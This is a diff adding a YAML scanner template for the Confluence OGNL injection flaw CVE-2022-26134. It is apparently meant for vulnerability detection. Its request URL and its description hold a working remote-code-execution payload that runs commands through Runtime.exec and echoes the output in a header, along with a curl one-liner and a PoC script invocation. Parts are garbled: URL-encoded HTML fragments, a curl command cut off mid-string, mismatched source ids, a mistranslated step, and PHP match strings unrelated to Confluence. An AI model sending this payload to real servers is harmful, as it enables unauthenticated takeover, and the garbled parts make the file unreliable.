@@ -1,0 +1,118 @@
+Id:
+VulnIde: 'vuln-Tss-5436'
+Name: 'Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）'
+CVEId: 'CVE-2022-26134'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22whoami%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cve/CVE-2022-26134'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE — 2022 — 26134 POC%3C/h1%3E
+  %3Cp%3E##描述%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EIn affected versions of Confluence Server and Data Center, 
+  an OGNL injection vulnerability exists that would allow an unauthenticated attacker to execute arbitrary code 
+  on a Confluence Server or Data Center instance.
+  %3C/pre%3E
+  %3Cp%3EPOC 编号%3C/p%3E
+  %3Col%3E
+  %3Cli%3Epython3 confluence.py -u http://127.0.0.1 -c whoami%3Cbr%3E
+  2.利润%3C/li%3E
+  %3C/ol%3E
+  %3Cp%3E##有效负载%3Cbr%3E
+  URL解码的有效负载：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E/${(#a=@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec("COMMAND").getInputStream(),"utf-8")).(@com.opensymphony.webwork.ServletActionContext@getResponse().setHeader("X-Cmd-Response",#a))}/
+  %3C/pre%3E
+  %3Cp%3E这会在目标服务器上执行命令，并将输出发送回X-Cmd-Response标头中。%3C/p%3E
+  %3Cp%3E您还可以使用 %3Cstrong%3Ecurl%3C/strong%3E：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl -kI "http://127.0.0.1/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22whoami%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9239）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109239
+  https://github.com/alcaparra/CVE-2022-26134
+  https://jira.atlassian.com/browse/CONFSERVER-79016
+  https://jira.atlassian.com/browse/CONFSERVER-79016%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+    Description: |
+      【语料描述】Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE — 2022 — 26134 POC%3C/h1%3E
+      %3Cp%3E##描述%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EIn affected versions of Confluence Server and Data Center, 
+      an OGNL injection vulnerability exists that would allow an unauthenticated attacker to execute arbitrary code 
+      on a Confluence Server or Data Center instance.
+      %3C/pre%3E
+      %3Cp%3EPOC 编号%3C/p%3E
+      %3Col%3E
+      %3Cli%3Epython3 confluence.py -u http://127.0.0.1 -c whoami%3Cbr%3E
+      2.利润%3C/li%3E
+      %3C/ol%3E
+      %3Cp%3E##有效负载%3Cbr%3E
+      URL解码的有效负载：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E/${(#a=@org.apache.commons.io.IOUtils@toString(@java.lang.Runtime@getRuntime().exec("COMMAND").getInputStream(),"utf-8")).(@com.opensymphony.webwork.ServletActionContext@getResponse().setHeader("X-Cmd-Response",#a))}/
+      %3C/pre%3E
+      %3Cp%3E这会在目标服务器上执行命令，并将输出发送回X-Cmd-Response标头中。%3C/p%3E
+      %3Cp%3E您还可以使用 %3Cstrong%3Ecurl%3C/strong%3E：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl -kI "http://127.0.0.1/%24%7B%28%23a%3D%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%22whoami%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%28%40com.opensymphony.webwork.ServletActionContext%40getResponse%28%29.setHeader%28%
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9239）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9239)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9239). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
